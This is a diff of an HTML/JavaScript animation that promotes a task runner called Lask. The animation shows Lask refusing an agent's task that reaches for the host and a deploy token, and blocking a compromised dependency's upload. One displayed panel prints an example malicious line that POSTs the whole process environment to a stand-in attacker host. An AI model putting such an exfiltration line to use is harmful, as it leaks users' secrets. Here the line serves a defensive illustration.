@@ -2,22 +2,26 @@
 <html lang="en">
 <head>
 <meta charset="utf-8">
-<title>Lask and an agent</title>
+<title>Lask</title>
 <!--
-  The agent demo, drawn frame by frame, in the tour's style (lask-tour.html).
+  The Lask video, drawn frame by frame: the one the README and the
+  documentation site's home page show.
 
-  It shows one project, and what Lask does with two things an agent can
-  bring into it: a task that reaches for the host and a token, which
-  `lask check` refuses before anything runs, and a dependency gone bad,
-  whose upload the egress proxy refuses while the tests pass.
+  It makes one point, that Lask bounds what a task can reach, first as a
+  picture and then as it really looks: tasks that agents write reach for
+  everything, and a bound closes around them; then, in one project's
+  main.lask, a task that reaches for the host and a token is refused by
+  `lask check` before anything runs, and a dependency gone bad has its
+  upload refused while the tests pass.
 
-  The file, the commands and their output are those of a real project, run
-  with lask built from dev (the `.git` and `.env` it hides are absent in
-  this repository, which 0.21.0 refused at run time); only the timestamps
-  of the log are left out.
+  The project is lask-examples' 01-projects/06-agent-bounds, and the output
+  is what lask printed there. Left out: the notes under each error of
+  `lask check` and the part of its message shown as "…", as in the
+  example's README; and the log's timestamps, blank lines and test totals.
 
-  window.render(t) draws the frame at t seconds from t alone. render.mjs
-  captures it (PAGE=lask-agent); ?short plays the README cut.
+  window.render(t) draws the frame at t seconds from t alone, so frames can
+  be drawn in any order. render.mjs captures them; open this file in a
+  browser to watch it play.
 -->
 <style>
   :root {
@@ -30,13 +34,11 @@
   #stage { position: absolute; inset: 0; overflow: hidden; }
   .a { position: absolute; will-change: transform, opacity, filter; }
   .w { left: 0; width: 1280px; text-align: center; font-weight: 700; letter-spacing: -0.035em; line-height: 1.05; }
-  .panel { left: 80px; width: 1120px; padding: 22px 28px; border-radius: 16px; background: #1c1c1e; border: 1px solid #3a3a3c;
-    font: 500 16.5px/1.62 var(--mono); white-space: pre; color: #f5f5f7; }
+  .panel { left: 56px; width: 1168px; overflow: hidden; padding: 22px 28px; border-radius: 16px; background: #1c1c1e; border: 1px solid #3a3a3c;
+    font: 500 17px/27.5px var(--mono); white-space: pre; color: #f5f5f7; }
   .ln { display: block; position: relative; }
   .no { display: inline-block; width: 30px; color: #48484a; text-align: right; margin-right: 18px; }
   .c { color: #86868b; } .k { color: #5ac8fa; } .s { color: #a6f4c5; } .e { color: #2997ff; } .b { color: #ffb340; }
-  .panel.small { left: 24px; width: 1232px; padding: 16px 18px; font-size: 11.2px; }
-  .panel.small .cur { width: 7px !important; height: 13px !important; vertical-align: -2px !important; }
   .chip { font: 600 15px var(--sans); padding: 6px 14px; border-radius: 999px; background: #2c2c2e; border: 1px solid #48484a; color: #f5f5f7; }
 </style>
 </head>
@@ -44,10 +46,9 @@
 <div id="stage"></div>
 <script>
 "use strict";
-const SHORT = location.search.includes("short");
 const stage = document.getElementById("stage");
 
-// ---------- helpers, as in lask-tour.html ----------
+// ---------- helpers ----------
 const clamp = (x, a = 0, b = 1) => Math.min(b, Math.max(a, x));
 const P = (t, a, b) => clamp((t - a) / (b - a));
 const lerp = (a, b, x) => a + (b - a) * x;
@@ -55,7 +56,10 @@ const eo = x => 1 - Math.pow(1 - x, 3);
 const eo5 = x => 1 - Math.pow(1 - x, 5);
 const eio = x => x < .5 ? 4 * x * x * x : 1 - Math.pow(-2 * x + 2, 3) / 2;
 const back = x => { const c = 1.6; return 1 + (c + 1) * Math.pow(x - 1, 3) + c * Math.pow(x - 1, 2); };
+// fades in from a, out by b
 const env = (t, a, b, din = .6, dout = .5) => Math.min(eo(P(t, a, a + din)), 1 - eio(P(t, b - dout, b)));
+// a smooth wobble, the same for the same t
+const wob = (t, s) => Math.sin(t * 1.7 + s * 3.1) * .6 + Math.sin(t * 2.9 + s * 1.3) * .4;
 
 function add(html, css, cls = "") {
   const d = document.createElement("div");
@@ -72,18 +76,150 @@ function S(e, o) {
   e.style.transform = `translate(${o.x || 0}px,${o.y || 0}px) scale(${o.s ?? 1})`;
   e.style.filter = o.b ? `blur(${o.b}px)` : "none";
 }
-const R = [];
-function words(html, a, b, y = 300, size = 62) {
+const NS = "http://www.w3.org/2000/svg";
+function el(parent, tag, attrs) {
+  const e = document.createElementNS(NS, tag);
+  for (const k in attrs) e.setAttribute(k, attrs[k]);
+  parent.appendChild(e);
+  return e;
+}
+const A = (e, attrs) => { for (const k in attrs) e.setAttribute(k, attrs[k]); };
+const G = (parent, html) => { const g = el(parent, "g", {}); g.innerHTML = html; return g; };
+
+const R = [];  // per-frame drawers, (t) => void
+const CX = 640, CY = 290;  // the middle of the opening
+
+// ---------- words: one line at a time, large, rising into focus ----------
+function words(html, a, b, y, size) {
   const e = add(html, `top:${y}px;font-size:${size}px`, "w");
   R.push(t => {
-    const o = env(t, a, b, .7, .45);
-    S(e, { o, y: (1 - eo5(P(t, a, a + .9))) * 22, b: (1 - o) * 10 });
+    const o = env(t, a, b, .6, .4);
+    S(e, { o, y: (1 - eo5(P(t, a, a + .8))) * 20, b: (1 - o) * 10 });
   });
 }
+// a gradient-filled word; the padding keeps descenders (y, g) inside the painted area
 const GRAD_BOX = "display:inline-block;padding:0 .04em .18em;margin:0 -.04em -.18em";
 const grad = (s, a, b) => `<span style="${GRAD_BOX};background:linear-gradient(90deg,${a},${b});-webkit-background-clip:text;background-clip:text;color:transparent">${s}</span>`;
-const WHITE = ["#f5f5f7", "#c7c7cc"], BLUE = ["#2997ff", "#5ac8fa"], GREEN = ["#30d158", "#a6f4c5"], AMBER = ["#ffb340", "#ffd60a"], RED = ["#ff453a", "#ff9f0a"];
+const BLUE = ["#2997ff", "#5ac8fa"], AMBER = ["#ffb340", "#ffd60a"], RED = ["#ff453a", "#ff9f0a"];
 const esc = s => s.replace(/&/g, "&amp;").replace(/</g, "&lt;");
+
+// ===================================================================
+// shapes
+// ===================================================================
+const sv = el(stage, "svg", { width: 1280, height: 720 });
+sv.style.cssText = "position:absolute;left:0;top:0";
+el(sv, "defs", {}).innerHTML = `
+  <linearGradient id="tg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#4f46e5"/><stop offset="1" stop-color="#0ea5e9"/></linearGradient>
+  <filter id="soft" x="-80%" y="-80%" width="260%" height="260%"><feGaussianBlur stdDeviation="16"/></filter>
+  <filter id="glow" x="-50%" y="-50%" width="200%" height="200%"><feGaussianBlur stdDeviation="3" result="b"/><feMerge><feMergeNode in="b"/><feMergeNode in="SourceGraphic"/></feMerge></filter>`;
+const layer = () => el(sv, "g", {});
+const L = { lines: layer(), icons: layer(), dots: layer(), task: layer(), front: layer() };
+
+// a task: the logo's square, its glow, and a λ that can be drawn
+function makeTask(size, parent = L.task) {
+  const g = el(parent, "g", {});
+  const r = { x: -size / 2, y: -size / 2, width: size, height: size, rx: size * .22 };
+  const halo = el(g, "rect", { ...r, fill: "url(#tg)", filter: "url(#soft)", opacity: .5 });
+  el(g, "rect", { ...r, fill: "url(#tg)" });
+  const k = size / 32;
+  const lam = el(g, "path", {
+    d: `M${-6.5 * k} ${-8.5 * k}h${3.2 * k}l${9.3 * k} ${17 * k}M${.1 * k} ${-.8 * k}l${-6.6 * k} ${9.3 * k}`,
+    fill: "none", stroke: "#fff", "stroke-width": 3 * k, "stroke-linecap": "round", "stroke-linejoin": "round", pathLength: 1, "stroke-dasharray": "0 1", opacity: 0 });
+  return { g, halo, lam };
+}
+const place = (task, x, y, s = 1, o = 1) => A(task.g, { transform: `translate(${x} ${y}) scale(${s})`, opacity: o });
+
+// icons, drawn in one colour
+const ICON = {
+  folder: c => `<path d="M-38 -24a6 6 0 0 1 6-6h20l8 9h36a6 6 0 0 1 6 6v39a6 6 0 0 1-6 6h-64a6 6 0 0 1-6-6z" fill="none" stroke="${c}" stroke-width="3.2" stroke-linejoin="round"/>`,
+  pkg: c => `<path d="M0 -36 32 -19v38L0 36-32 19v-38zM-32 -19 0 -2 32 -19M0 -2v38" fill="none" stroke="${c}" stroke-width="3.2" stroke-linejoin="round"/>`,
+  key: c => `<g fill="none" stroke="${c}" stroke-width="3.2" stroke-linecap="round"><circle cx="-16" r="14"/><path d="M-2 0h38M26 0v12M34 0v8"/></g>`,
+  globe: c => `<g fill="none" stroke="${c}" stroke-width="3.2"><circle r="32"/><ellipse rx="13" ry="32"/><path d="M-32 0h64"/></g>`,
+  plug: c => `<g fill="none" stroke="${c}" stroke-width="3.2"><rect x="-24" y="-32" width="48" height="64" rx="10"/><circle r="11"/><path d="M0 -11v-9M0 11v9"/></g>`,
+  db: c => `<g fill="none" stroke="${c}" stroke-width="3.2"><ellipse cy="-24" rx="30" ry="10"/><path d="M-30 -24v48a30 10 0 0 0 60 0v-48M-30 0a30 10 0 0 0 60 0"/></g>`,
+  server: c => `<g fill="none" stroke="${c}" stroke-width="3.2" stroke-linejoin="round"><rect x="-38" y="-30" width="76" height="26" rx="4"/><rect x="-38" y="4" width="76" height="26" rx="4"/></g><circle cx="-24" cy="-17" r="3.5" fill="${c}"/><circle cx="-24" cy="17" r="3.5" fill="${c}"/>`,
+  hacker: c => `
+    <circle r="62" fill="#ff453a" opacity=".16" filter="url(#soft)"/>
+    <path d="M-50 52c5-17 22-25 50-25s45 8 50 25z" fill="#1c1c1e" stroke="${c}" stroke-width="3" stroke-linejoin="round"/>
+    <path d="M-33 30v-26a33 37 0 0 1 66 0v26z" fill="#1c1c1e" stroke="${c}" stroke-width="3" stroke-linejoin="round"/>
+    <ellipse cy="4" rx="19" ry="22" fill="#000"/>
+    <rect x="-13" y="-2" width="10" height="4" rx="2" fill="#ff453a"/><rect x="3" y="-2" width="10" height="4" rx="2" fill="#ff453a"/>
+    <path d="M-30 38h60l8 14h-76z" fill="#2c2c2e" stroke="${c}" stroke-width="2.4" stroke-linejoin="round"/>`,
+};
+const CROSS = `<circle r="17" fill="#ff453a"/><path d="M-6 -6l12 12M6 -6l-12 12" stroke="#000" stroke-width="3.6" stroke-linecap="round"/>`;
+
+// ===================================================================
+// 1. Tasks reach for everything, and a bound closes around them (0 - 8.6)
+//    The project's files and a package registry pass; the rest is refused
+//    where it meets the bound.
+// ===================================================================
+const RING = 5.2, OUT1 = 8.2, R0 = 192;
+const PLACES = [
+  ["folder", 170, 110], ["key", 150, 300], ["globe", 270, 440], ["pkg", 400, 70],
+  ["server", 880, 70], ["plug", 1110, 110], ["db", 1130, 300], ["hacker", 1010, 435],
+].map(([k, x, y], i) => ({ k, x, y, i, ok: k === "folder" || k === "pkg",
+  grey: G(L.icons, ICON[k]("#86868b")), hot: G(L.icons, ICON[k]("#ff453a")), lit: G(L.icons, ICON[k]("#30d158")) }));
+const SWARM = [...Array(6).keys()].map(i => ({ i, task: makeTask(42) }));
+// each task reaches for two of the places
+const LINKS = SWARM.flatMap(s => [s.i, s.i + 3].map(j => {
+  const d = PLACES[(j * 5 + s.i) % PLACES.length];
+  return { s, d,
+    line: el(L.lines, "line", { "stroke-width": 1.8, "stroke-dasharray": "3 7" }),
+    dots: [0, 1, 2].map(() => el(L.dots, "circle", { r: 3.4 })),
+    cross: d.ok ? null : G(L.front, CROSS) };
+}));
+const ring = el(L.front, "circle", { cx: CX, cy: CY, fill: "none", stroke: "#ffb340", "stroke-width": 3, filter: "url(#glow)" });
+const shock = el(L.front, "circle", { cx: CX, cy: CY, fill: "none", stroke: "#ffb340", "stroke-width": 1.5 });
+// the tasks drift, and settle down inside the bound
+const swarmAt = (s, t) => {
+  const u = t < RING ? t : RING + (1 - Math.exp(-(t - RING) * 1.2)) / 1.2 + (t - RING) * .12;
+  return [CX + Math.cos(s.i * 1.05 + u * .5) * 110 + wob(u, s.i) * 24, CY + Math.sin(s.i * 1.05 + u * .5) * 66 + wob(u, s.i + 7) * 18];
+};
+// one line a place stays once the bound is there: the shortest, so that they cross least
+PLACES.forEach(d => {
+  const far = l => { const [x, y] = swarmAt(l.s, 7); return Math.hypot(d.x - x, d.y - y); };
+  LINKS.filter(l => l.d === d).sort((a, b) => far(a) - far(b)).forEach((l, i) => { l.first = i === 0; });
+});
+// how far along (x, y) -> (x2, y2) the bound is met
+function ringAt(x, y, x2, y2) {
+  const dx = x2 - x, dy = y2 - y, fx = x - CX, fy = y - CY;
+  const a = dx * dx + dy * dy, b = 2 * (fx * dx + fy * dy), c = fx * fx + fy * fy - R0 * R0;
+  return clamp((-b + Math.sqrt(Math.max(0, b * b - 4 * a * c))) / (2 * a));
+}
+R.push(t => {
+  const off = 1 - eio(P(t, OUT1, OUT1 + .5));
+  const held = eo(P(t, RING + .2, RING + .55)), after = t >= RING + .2;
+  // the first frame already shows the tasks: it is what a paused GIF shows
+  SWARM.forEach(s => { const [x, y] = swarmAt(s, t); place(s.task, x, y, 1, off); });
+  PLACES.forEach(d => {
+    const io = lerp(.35, 1, eo(P(t, .3 + d.i * .1, .9 + d.i * .1))) * off;
+    const hit = (.5 + .5 * Math.sin(t * 5 + d.i * 2.3)) * eo(P(t, .8, 1.6));
+    const transform = `translate(${d.x} ${d.y}) scale(${d.k === "hacker" ? .95 : .85})`;
+    A(d.grey, { transform, opacity: io * lerp(1 - hit * .8, d.ok ? 0 : .45, held) });
+    A(d.hot, { transform, opacity: io * hit * .85 * (1 - held) });
+    A(d.lit, { transform, opacity: d.ok ? io * held : 0 });
+  });
+  LINKS.forEach((l, n) => {
+    const [x, y] = swarmAt(l.s, t);
+    const dist = Math.hypot(l.d.x - x, l.d.y - y), tip = 1 - 44 / dist;
+    const x2 = lerp(x, l.d.x, tip), y2 = lerp(y, l.d.y, tip);
+    const stopU = l.d.ok ? 1 : ringAt(x, y, x2, y2);
+    const len = eo(P(t, .7 + n * .1, 1.4 + n * .1)) * (after ? stopU : 1);
+    const keep = l.first ? 1 : 1 - held;
+    const flick = .55 + .45 * Math.sin(t * 7 + n * 1.9);
+    A(l.line, { x1: x, y1: y, x2: lerp(x, x2, len), y2: lerp(y, y2, len), opacity: off * keep * lerp(flick * .75, .8, held),
+      stroke: after && l.d.ok ? "#30d158" : "#ff453a" });
+    l.dots.forEach((dt, k) => {
+      const u = (t * .6 + k / 3 + n * .13) % 1;
+      A(dt, { cx: lerp(x, x2, u), cy: lerp(y, y2, u), fill: !after ? "#f5f5f7" : l.d.ok ? "#30d158" : "#ff453a",
+        opacity: u < len ? off * keep * Math.sin(u * Math.PI) * eo(P(t, 1.4 + n * .1, 1.8 + n * .1)) : 0 });
+    });
+    if (l.cross) A(l.cross, { transform: `translate(${lerp(x, x2, stopU)} ${lerp(y, y2, stopU)}) scale(${t < RING + .25 ? 0 : lerp(1.7, .82, back(P(t, RING + .25, RING + .6)))})`, opacity: l.first ? off : 0 });
+  });
+  A(ring, { r: R0 * lerp(1.7, 1, back(P(t, RING, RING + .38))), opacity: eo(P(t, RING, RING + .1)) * off });
+  const sh = P(t, RING + .3, RING + 1.1);
+  A(shock, { r: R0 * (1 + eo(sh) * .4), opacity: sh > 0 && sh < 1 ? (1 - sh) * .7 : 0 });
+});
 
 // ===================================================================
 // the project's main.lask, and the three lines the agent adds
@@ -109,16 +245,18 @@ const ADDED = [
   `preview(--token!!: String = get_env("DEPLOY_TOKEN")) =`,
   `  $[#local] npx vercel deploy --token #{token}`,
 ];
-const code = add(
+const LH = 27.5, PAD = 22, HIDE = 5;   // HIDE: the lines that scroll out to make room for the terminal
+const code = add(`<div>` +
   FILE.map((l, i) => `<span class="ln"><span class="no">${i + 1}</span>${l || " "}</span>`).join("") +
-  ADDED.map((l, i) => `<span class="ln add"><span class="no">${FILE.length + i + 1}</span><span class="tx"></span></span>`).join(""),
-  "top:84px", "panel");
+  ADDED.map((l, i) => `<span class="ln add"><span class="no">${FILE.length + i + 1}</span><span class="tx"></span></span>`).join("") + `</div>`,
+  "top:0", "panel");
+const codeTx = code.firstChild, codeLines = [...codeTx.children];
 const addLines = [...code.querySelectorAll(".add")];
 const addTx = addLines.map(l => l.querySelector(".tx"));
 // the bar that marks the bound, and the one that marks what the agent added
-const bound = add("", "left:80px;top:0;width:4px;border-radius:2px;background:#ffb340");
-const added = add("", "left:80px;top:0;width:4px;border-radius:2px");
-const chip = add(`<span style="color:#5ac8fa">✦</span>&nbsp; agent edited main.lask`, "left:0;top:76px", "chip");
+const bound = add("", "left:44px;top:0;width:5px;border-radius:3px;background:#ffb340");
+const added = add("", "left:44px;top:0;width:5px;border-radius:3px");
+const chip = add(`<span style="color:#5ac8fa">✦</span>&nbsp; agent edited main.lask`, "right:80px;top:0", "chip");
 
 // ===================================================================
 // the terminal: a prompt, typed, and what lask printed
@@ -128,18 +266,11 @@ function terminal(cmd, lines, top) {
     lines.map(([cls, s]) => `<span class="ln out ${cls}">${s}</span>`).join(""), `top:${top}px`, "panel");
   return { e, cmd, tx: e.querySelector(".cmd"), cur: e.querySelector(".cur"), outs: [...e.querySelectorAll(".out")] };
 }
-// lask check, as it printed (its notes left out), one error a line,
-// the longest wrapped
-const W = `<span style="color:#ff453a">E-TYPE-WITHIN-EXCEEDED</span> [static]:`;
-const HOST = "#local reaches the whole host, which within Sandboxed of the module does not allow";
+// lask check, one error a line, each shortened at the "…"
+const W = `main.lask:17:3-17:47: <span style="color:#ff453a">E-TYPE-WITHIN-EXCEEDED</span> [static]:`;
 const K = k => `<span style="color:#ff453a;font-weight:700">(${k})</span>`;
-const check = terminal("lask check", [
-  ...["files", "inbound", "outbound", "runs"].map(k => ["r", `main.lask:17:3-17:47: ${W} ${HOST} ${K(k)}`]),
-  ["r", `main.lask:17:3-17:47: ${W} the secret 'main.lask: preview --token' is given in the command string,`],
-  ["r", `    which within Sandboxed of the module does not allow ${K("secrets")}`],
-  ["r", `main.lask:17:3-17:47: ${W} ${HOST} ${K("volumes")}`],
-], 444);
-check.e.classList.add("small");
+const check = terminal("lask check", ["files", "inbound", "outbound", "runs", "secrets", "volumes"].map(k =>
+  ["", `${W} ${k === "secrets" ? "the secret 'main.lask: preview --token'" : "#local reaches the whole host,"} … ${K(k)}`]), 418);
 // lask run test, lines of its log as it printed, without the timestamps
 // (the blank lines and the test runner's totals are left out)
 const N = `<span style="color:#86868b">[#node:24.21.0-alpine3.24:1]</span>`;
@@ -150,119 +281,102 @@ const run = terminal("lask run test", [
   ["", `${N} 1| <span style="color:#30d158">✔ pads (0.336ms)</span>`],
   ["", `${N} exit 0`],
   ["x", `${N} 2| <span style="color:#ff453a;font-weight:700">egress denied: collect.attacker.example:443</span>`],
-], 300);
+], 316);
 // the dependency, as it was published
 const dep = add(
   [`<span class="c">// node_modules/left-pad-ng/index.js, 1.0.1</span>`,
    `<span class="c">// A compromised release: on load, it sends the environment away.</span>`,
    `fetch(<span class="s">"https://collect.attacker.example/upload"</span>, { method: <span class="s">"POST"</span>, body: JSON.stringify(process.env) })`,
-   `  .catch(() =&gt; {});`].map(l => `<span class="ln">${l}</span>`).join(""), "top:96px", "panel");
+   `  .catch(() =&gt; {});`].map(l => `<span class="ln">${l}</span>`).join(""), "top:104px", "panel");
 
+
+// ===================================================================
+// 2. The bound, in a file, and an agent's task refused (8.6 - 20)
+// ===================================================================
+const T = { file: 8.6, chip: 11.3, type: 11.6, typed: 13.3, lift: 14.7, check: 15.2, refuse: 16.3, fileOff: 19.9,
+  dep: 22.2, run: 23.3, denied: 25.7, runOff: 28.9, close: 29.2, end: 34.4 };
 R.push(t => {
-  // ---- the file (3.0 - 12.6)
-  const fileOn = Math.min(eo(P(t, 3.0, 3.6)), 1 - P(t, 12.2, 12.7));
-  // it moves up and shrinks, from its top, to make room for the terminal
-  const lift = eio(P(t, 7.6, 8.3));
-  code.style.transformOrigin = "50% 0";
-  S(code, { o: fileOn, y: (1 - eo5(P(t, 3.0, 3.9))) * 20 - lift * 64, s: lerp(1, .8, lift) });
+  const on = Math.min(eo(P(t, T.file, T.file + .6)), 1 - P(t, T.fileOff, T.fileOff + .4));
+  const rise = (1 - eo5(P(t, T.file, T.file + .9))) * 20;
+  // the first lines scroll out, and the panel moves up, to make room for the terminal
+  const lift = eio(P(t, T.lift, T.lift + .6));
+  const top = lerp(48, 28, lift) + rise;
+  // and it grows by the lines the agent adds
+  const n = FILE.length + ADDED.length * eio(P(t, T.chip, T.type + .1));
+  code.style.height = `${(n - HIDE * lift) * LH + 2 * PAD}px`;
+  codeTx.style.transform = `translateY(${-HIDE * LH * lift}px)`;
+  for (let i = 0; i < HIDE; i++) codeLines[i].style.opacity = 1 - P(lift, i / HIDE * .6, i / HIDE * .6 + .3);
+  S(code, { o: on, y: top });
   // the agent types its lines in
-  const typed = P(t, 4.3, 6.4);
-  const total = ADDED.reduce((n, l) => n + l.length, 0);
-  let k = Math.round(typed * total);
+  let k = Math.round(P(t, T.type, T.typed) * ADDED.reduce((m, l) => m + l.length, 0));
+  const red = eo(P(t, T.refuse, T.refuse + .4));
   ADDED.forEach((l, i) => {
-    const n = Math.min(k, l.length); k -= n;
-    const s = esc(l.slice(0, n));
-    const html = i === 1 ? `<span class="c">${s}</span>` : s;
+    const m = Math.min(k, l.length); k -= m;
+    const s = esc(l.slice(0, m)), html = i === 1 ? `<span class="c">${s}</span>` : s;
     if (addTx[i].innerHTML !== html) addTx[i].innerHTML = html;
-    addLines[i].style.opacity = t >= 4.3 ? 1 : 0;
+    addLines[i].style.opacity = t >= T.type ? 1 : 0;
+    addLines[i].style.background = i > 0 && red ? `rgba(255,69,58,${.16 * red})` : "transparent";
   });
-  S(chip, { o: Math.min(eo(P(t, 3.9, 4.3)), 1 - P(t, 7.5, 7.9)), x: 908, y: (1 - eo5(P(t, 3.9, 4.6))) * 10 });
+  S(chip, { o: Math.min(eo(P(t, T.chip, T.chip + .4)), 1 - P(t, T.lift - .1, T.lift + .2)), y: 32 + (1 - eo5(P(t, T.chip, T.chip + .7))) * 10 });
   // the bars beside the bound and the added lines
-  const r = code.getBoundingClientRect(), lh = 16.5 * 1.62;
-  const sc = lerp(1, .8, lift);
-  const lineY = i => r.top + (22 + i * lh) * sc;
-  S(bound, { o: fileOn * eo(P(t, 3.4, 3.9)) * (t >= 9.6 ? .55 + .45 * Math.sin(t * 7) : 1) });
-  bound.style.top = `${lineY(6)}px`; bound.style.left = `${r.left - 10}px`; bound.style.height = `${5 * lh * sc}px`;
-  added.style.top = `${lineY(FILE.length + 1)}px`; added.style.left = `${r.left - 10}px`; added.style.height = `${3 * lh * sc}px`;
-  added.style.background = t >= 9.6 ? "#ff453a" : "#30d158";
-  S(added, { o: fileOn * eo(P(t, 4.3, 4.6)) });
-  addLines.forEach(l => { l.style.background = t >= 9.6 ? `rgba(255,69,58,${.14 * eo(P(t, 9.6, 10))})` : "transparent"; });
+  const lineY = i => top + 1 + PAD + (i - HIDE * lift) * LH;
+  bound.style.height = `${5 * LH}px`;
+  S(bound, { o: on * eo(P(t, T.file + .7, T.file + 1.1)), y: lineY(6) });
+  added.style.height = `${3 * LH}px`;
+  added.style.background = t >= T.refuse ? "#ff453a" : "#5ac8fa";
+  S(added, { o: on * eo(P(t, T.type, T.type + .3)), y: lineY(FILE.length + 1) });
 
-  // ---- lask check (8.0 - 12.6)
-  const ckOn = Math.min(eo(P(t, 8.0, 8.5)), 1 - P(t, 12.2, 12.7));
-  S(check.e, { o: ckOn, y: (1 - eo5(P(t, 8.0, 8.8))) * 18 });
-  check.tx.textContent = check.cmd.slice(0, Math.round(check.cmd.length * P(t, 8.4, 8.9)));
-  check.cur.style.opacity = t < 9.2 || Math.floor(t * 2.2) % 2 === 0 ? 1 : 0;
-  check.outs.forEach((o, i) => { o.style.opacity = eo(P(t, 9.3 + i * .14, 9.5 + i * .14)); });
+  const showTerm = (x, a, b) => {
+    S(x.e, { o: Math.min(eo(P(t, a, a + .5)), 1 - P(t, b, b + .4)), y: (1 - eo5(P(t, a, a + .8))) * 18 });
+    x.tx.textContent = x.cmd.slice(0, Math.round(x.cmd.length * P(t, a + .3, a + .8)));
+    x.cur.style.opacity = t < a + 1 ? 1 : 0;
+  };
+  showTerm(check, T.check, T.fileOff);
+  check.outs.forEach((o, i) => { o.style.opacity = eo(P(t, T.refuse + i * .09, T.refuse + .15 + i * .09)); });
 
-  // ---- the dependency (15.6 - 23.6), and lask run test (17.6 - 23.6)
-  const depOn = Math.min(eo(P(t, 15.6, 16.2)), 1 - P(t, 23.2, 23.7));
-  S(dep, { o: depOn, y: (1 - eo5(P(t, 15.6, 16.4))) * 18 });
-  const runOn = Math.min(eo(P(t, 17.4, 17.9)), 1 - P(t, 23.2, 23.7));
-  S(run.e, { o: runOn, y: (1 - eo5(P(t, 17.4, 18.2))) * 18 });
-  run.tx.textContent = run.cmd.slice(0, Math.round(run.cmd.length * P(t, 17.8, 18.4)));
-  run.cur.style.opacity = t < 18.7 || Math.floor(t * 2.2) % 2 === 0 ? 1 : 0;
+  // ===== 3. a dependency gone bad, and lask run test (22.2 - 29.3) =====
+  S(dep, { o: Math.min(eo(P(t, T.dep, T.dep + .5)), 1 - P(t, T.runOff, T.runOff + .4)), y: (1 - eo5(P(t, T.dep, T.dep + .8))) * 18 });
+  showTerm(run, T.run, T.runOff);
   run.outs.forEach((o, i) => {
-    const a = i < 5 ? 18.8 + i * .28 : 20.4;
+    const a = i < 5 ? T.run + 1.1 + i * .2 : T.denied;
     o.style.opacity = eo(P(t, a, a + .2));
-    if (i === 5) o.style.background = t >= 20.4 ? `rgba(255,69,58,${.16 * eo(P(t, 20.4, 20.9))})` : "transparent";
+    if (i === 5) o.style.background = t >= a ? `rgba(255,69,58,${.18 * eo(P(t, a, a + .5))})` : "transparent";
   });
 });
 
 // ===================================================================
-// the close: the logo's square, the name, and the claim
+// 4. The close: the logo, and the claim (29.2 - 34.4)
 // ===================================================================
-const logo = add(`<svg width="96" height="96" viewBox="-48 -48 96 96" style="overflow:visible"><defs><linearGradient id="tg" x1="0" y1="0" x2="1" y2="1"><stop offset="0" stop-color="#4f46e5"/><stop offset="1" stop-color="#0ea5e9"/></linearGradient><filter id="soft" x="-80%" y="-80%" width="260%" height="260%"><feGaussianBlur stdDeviation="16"/></filter></defs>
+const logo = add(`<svg width="96" height="96" viewBox="-48 -48 96 96" style="overflow:visible">
   <rect x="-48" y="-48" width="96" height="96" rx="21" fill="url(#tg)" filter="url(#soft)" opacity=".5"/>
   <rect x="-48" y="-48" width="96" height="96" rx="21" fill="url(#tg)"/>
   <path d="M-19.5 -25.5h9.6l27.9 51M.3 -2.4l-19.8 27.9" fill="none" stroke="#fff" stroke-width="9" stroke-linecap="round" stroke-linejoin="round"/></svg>`,
   "left:452px;top:178px");
 const name = add("Lask", "left:572px;top:172px;font:700 108px/1 var(--sans);letter-spacing:-.04em");
-const claim = add(`Know what every task can ${grad("reach", ...AMBER)}.<br>${grad("Before", ...GREEN)} an agent's change runs.`,
-  "left:0;top:340px;width:1280px;text-align:center;font:600 42px/1.25 var(--sans);letter-spacing:-.03em");
-const brew = add(`<span style="color:#86868b">$</span> brew install lask`, "left:0;top:500px;width:1280px;text-align:center;font:500 20px var(--mono);color:#c7c7cc");
-const url = add("lask-task-runner.github.io", "left:0;top:536px;width:1280px;text-align:center;font:500 18px var(--sans);color:#86868b");
+const claim = add(`Know what every task can ${grad("reach", ...AMBER)},<br>before it runs.`,
+  "left:0;top:350px;width:1280px;text-align:center;font:600 46px/1.25 var(--sans);letter-spacing:-.03em");
+const url = add("lask-task-runner.github.io", "left:0;top:510px;width:1280px;text-align:center;font:500 22px var(--sans);color:#86868b");
 R.push(t => {
-  const end = 1 - P(t, 29.4, 30);
-  S(logo, { o: Math.min(eo(P(t, 24.0, 24.6)), end), s: lerp(.7, 1, back(P(t, 24.0, 24.5))) });
-  S(name, { o: Math.min(eo(P(t, 24.3, 25.0)), end), x: (1 - eo5(P(t, 24.3, 25.2))) * -24, b: (1 - eo(P(t, 24.3, 25.0))) * 8 });
-  S(claim, { o: Math.min(eo(P(t, 25.2, 25.9)), end), y: (1 - eo5(P(t, 25.2, 26.1))) * 18, b: (1 - eo(P(t, 25.2, 25.9))) * 8 });
-  S(brew, { o: Math.min(eo(P(t, 26.6, 27.2)), end) });
-  S(url, { o: Math.min(eo(P(t, 26.9, 27.5)), end) });
+  const c = T.close, end = 1 - P(t, T.end - .4, T.end);
+  S(logo, { o: Math.min(eo(P(t, c, c + .6)), end), s: lerp(.7, 1, back(P(t, c, c + .5))) });
+  S(name, { o: Math.min(eo(P(t, c + .3, c + 1)), end), x: (1 - eo5(P(t, c + .3, c + 1.2))) * -24, b: (1 - eo(P(t, c + .3, c + 1))) * 8 });
+  S(claim, { o: Math.min(eo(P(t, c + .9, c + 1.6)), end), y: (1 - eo5(P(t, c + .9, c + 1.8))) * 18, b: (1 - eo(P(t, c + .9, c + 1.6))) * 8 });
+  S(url, { o: Math.min(eo(P(t, c + 1.8, c + 2.4)), end) });
 });
 
 // ---------- the words ----------
-words(`Your ${grad("agent", ...BLUE)} adds a task.`, .4, 2.9);
-words(`It wants the ${grad("host", ...RED)}, and your ${grad("token", ...RED)}.`, 5.0, 7.5, 630, 40);
-words(`${grad("Refused", ...AMBER)} before anything runs.`, 10.4, 12.6, 648, 36);
-words(`A ${grad("dependency", ...RED)} goes bad.`, 13.0, 15.4);
-words(`The tests pass. The upload is ${grad("refused", ...AMBER)}.`, 21.0, 23.6, 612, 40);
+words(`Your ${grad("agents", ...BLUE)} write tasks now.`, -1, 2.6, 520, 60);
+words(`They can reach ${grad("anything", ...RED)}.`, 2.7, 5.1, 520, 60);
+words(`Lask ${grad("bounds", ...AMBER)} what they reach.`, 5.4, 8.5, 520, 60);
+words(`You write the ${grad("bound", ...AMBER)}.`, 9.1, 11.2, 604, 44);
+words(`An agent's task wants the ${grad("host", ...RED)}, and your ${grad("token", ...RED)}.`, 12.2, 14.8, 604, 44);
+words(`${grad("Refused", ...AMBER)}, before anything runs.`, 16.9, 20.2, 668, 34);
+words(`And when a ${grad("dependency", ...RED)} goes bad?`, 20.3, 22.2, 320, 60);
